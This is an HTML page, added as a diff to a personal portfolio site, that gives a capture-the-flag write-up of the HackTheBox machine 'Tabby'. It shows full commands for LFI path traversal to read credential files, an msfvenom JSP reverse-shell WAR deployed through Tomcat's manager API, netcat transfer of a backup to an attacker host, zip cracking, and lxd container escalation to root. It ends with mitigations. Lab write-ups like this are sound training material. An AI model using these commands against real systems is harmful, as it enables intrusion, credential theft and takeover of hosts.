@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Tabby">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-11-02">
+    <meta name="machine-tags" content="nmap, lfi, tomcat, war, zip2john, password-reuse, lxd">
+    <meta name="machine-description" content="An LFI leaks tomcat-users.xml, the manager-script role deploys a WAR shell, a cracked backup gives ash, and lxd gives root.">
+    <title>exo-exe // Tabby</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Tabby</h1>
+                    <p class="post-subtitle">LFI to Tomcat creds, a WAR deploy for a shell, then lxd group to root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 2nd November 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, lfi, tomcat, war, zip2john, password-reuse, lxd</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>A <code>news.php?file=</code> LFI read Tomcat's <code>tomcat-users.xml</code> from the Debian-specific path. The user had the <code>manager-script</code> role, so we deployed a JSP reverse shell WAR through the text API. A password-protected backup zip owned by ash cracked to <code>admin@it</code>, which was also ash's password. Ash is in the <code>lxd</code> group, and a privileged container with the host filesystem mounted gave root.</p>
+                    <h2>Enumeration</h2>
+                    <p>Full TCP scan:</p>
+                    <pre><code>nmap -sT -sV -sC -p0- -T4 10.129.84.130 -oA Tabby
+</code></pre>
+                    <img src="../images/machines/tabby/tabby-01.webp" alt="Tabby screenshot 1" loading="lazy">
+                    <table>
+                    <thead>
+                    <tr>
+                    <th style="text-align: right;">Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td style="text-align: right;">22</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 8.2p1</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">80</td>
+                    <td>HTTP</td>
+                    <td>Apache httpd 2.4.41</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">8080</td>
+                    <td>HTTP</td>
+                    <td>Apache Tomcat</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>Port 80 is a hosting company site, Mega Hosting. It uses the hostname <code>megahosting.htb</code>, so we add that to <code>/etc/hosts</code>:</p>
+                    <img src="../images/machines/tabby/tabby-02.webp" alt="Tabby screenshot 2" loading="lazy">
+                    <p>Port 8080 is a default Tomcat 9 install page. It notes that the manager apps are restricted to users defined in <code>tomcat-users.xml</code>:</p>
+                    <img src="../images/machines/tabby/tabby-03.webp" alt="Tabby screenshot 3" loading="lazy">
+                    <h3>Local File Inclusion</h3>
+                    <p>The banner on port 80 about a data breach links to <code>news.php?file=statement</code>. A parameter that names a file is a classic place to look for LFI:</p>
+                    <img src="../images/machines/tabby/tabby-04.webp" alt="Tabby screenshot 4" loading="lazy">
+                    <p>Swapping <code>statement</code> for a path traversal to <code>/etc/passwd</code> works:</p>
+                    <pre><code>http://megahosting.htb/news.php?file=../../../../etc/passwd
+</code></pre>
+                    <img src="../images/machines/tabby/tabby-05.webp" alt="Tabby screenshot 5" loading="lazy">
+                    <p>The file shows a user called <code>ash</code> and a <code>tomcat</code> service account.</p>
+                    <h2>Foothold</h2>
+                    <h3>Finding the Tomcat credentials</h3>
+                    <p>The obvious target is <code>tomcat-users.xml</code>, but on Debian and Ubuntu the <code>tomcat9</code> package doesn't keep it in the usual <code>conf/</code> folder. Researching the package layout shows it lives under <code>/usr/share/tomcat9/etc/</code>. Reading it through the LFI gives us a manager user:</p>
+                    <pre><code>http://megahosting.htb/news.php?file=../../../../usr/share/tomcat9/etc/tomcat-users.xml
+</code></pre>
+                    <img src="../images/machines/tabby/tabby-06.webp" alt="Tabby screenshot 6" loading="lazy">
+                    <pre><code>&lt;user username=&quot;tomcat&quot; password=&quot;$3cureP4s5w0rd123!&quot; roles=&quot;admin-gui,manager-script&quot;/&gt;
+</code></pre>
+                    <p>The user has <code>admin-gui</code>, which lets us into the Virtual Host Manager but not the normal Manager GUI:</p>
+                    <img src="../images/machines/tabby/tabby-07.webp" alt="Tabby screenshot 7" loading="lazy">
+                    <p>More importantly it has <code>manager-script</code>, which gives access to Tomcat's text-based manager API. We can confirm it with curl:</p>
+                    <pre><code>curl -u 'tomcat:$3cureP4s5w0rd123!' http://10.129.84.130:8080/manager/text/list
+</code></pre>
+                    <img src="../images/machines/tabby/tabby-08.webp" alt="Tabby screenshot 8" loading="lazy">
+                    <h3>Deploying a WAR shell</h3>
+                    <p>The text API can deploy new applications, so we build a JSP reverse shell packaged as a WAR file:</p>
+                    <pre><code>msfvenom -p java/jsp_shell_reverse_tcp LHOST=[ATTACKER IP] LPORT=9001 -f war -o shell.war
+</code></pre>
+                    <p>Deploy it with a PUT to <code>/manager/text/deploy</code>. The password goes in single quotes so the shell doesn't expand the <code>$</code>:</p>
+                    <pre><code>curl -u 'tomcat:$3cureP4s5w0rd123!' -T shell.war 'http://10.129.84.130:8080/manager/text/deploy?path=/shell'
+</code></pre>
+                    <p>Start a listener and browse to the new app to trigger it:</p>
+                    <pre><code>nc -lnvp 9001
+curl http://10.129.84.130:8080/shell/
+</code></pre>
+                    <p>That gives us a shell as <code>tomcat</code>, which we upgrade with:</p>
+                    <pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+</code></pre>
+                    <h3>Moving to ash</h3>
+                    <p>The <code>tomcat</code> user can't read ash's home. Looking for files owned by ash turns up a backup in the web root:</p>
+                    <pre><code>find / -type f -user ash 2&gt;/dev/null
+/var/www/html/files/16162020_backup.zip
+</code></pre>
+                    <p>The zip is password protected, so we pull it back to Kali with netcat and crack it with John:</p>
+                    <pre><code># on Kali
+nc -lnvp 9002 &gt; 16162020_backup.zip
+# on Tabby
+nc [ATTACKER IP] 9002 &lt; /var/www/html/files/16162020_backup.zip
+
+zip2john 16162020_backup.zip &gt; zip.hash
+john zip.hash --wordlist=/usr/share/wordlists/rockyou.txt
+</code></pre>
+                    <p>The password is <code>admin@it</code>. The zip itself only holds an old copy of the website, but ash reuses the same password for their account:</p>
+                    <pre><code>su ash
+</code></pre>
+                    <p>That gives us the user flag in <code>/home/ash</code>.</p>
+                    <h2>Privilege Escalation</h2>
+                    <h3>lxd group</h3>
+                    <p>Checking ash's groups shows something interesting:</p>
+                    <pre><code>id
+uid=1000(ash) gid=1000(ash) groups=1000(ash),4(adm),24(cdrom),30(dip),46(plugdev),116(lxd)
+</code></pre>
+                    <p>Members of the <code>lxd</code> group can create and manage containers without sudo. A container can be made "privileged" and have the host's whole filesystem mounted inside it. Root in that container can then read and write anything on the host.</p>
+                    <h3>Building and importing an image</h3>
+                    <p>The box has no internet, so we build a small Alpine image on Kali:</p>
+                    <pre><code>git clone https://github.com/saghul/lxd-alpine-builder.git
+cd lxd-alpine-builder
+sudo ./build-alpine
+python3 -m http.server 8000
+</code></pre>
+                    <p>On Tabby, from ash's home directory, we download and import it, then run <code>lxd init</code> with the default answers to set up storage:</p>
+                    <pre><code>wget http://[ATTACKER IP]:8000/alpine-v3.13-x86_64.tar.gz
+lxc image import ./alpine-v3.13-x86_64.tar.gz --alias myimage
+lxd init
+</code></pre>
+                    <h3>Mounting the host</h3>
+                    <p>We create a privileged container from the image, mount the host's <code>/</code> at <code>/mnt/root</code>, then start it and get a shell inside:</p>
+                    <pre><code>lxc init myimage privesc -c security.privileged=true
+lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true
+lxc start privesc
+lxc exec privesc /bin/sh
+</code></pre>
+                    <p>Inside the container we're root, and the host's filesystem is under <code>/mnt/root</code>, so we can read the root flag:</p>
+                    <pre><code>cat /mnt/root/root/root.txt
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Knowing where a distro actually puts config files mattered here, since the default Tomcat path doesn't exist on Ubuntu's package. The <code>manager-script</code> role is easy to overlook because it doesn't give GUI access, but it can still deploy applications.</p>
+                    <ul>
+                        <li>Validate the <code>file</code> parameter against an allow-list rather than reading arbitrary paths.</li>
+                        <li>Give Tomcat users only the roles they need, and don't expose the manager remotely.</li>
+                        <li>Use unique, strong passwords for archives and accounts.</li>
+                        <li>Treat <code>lxd</code> group membership as root-equivalent and only grant it to admins.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
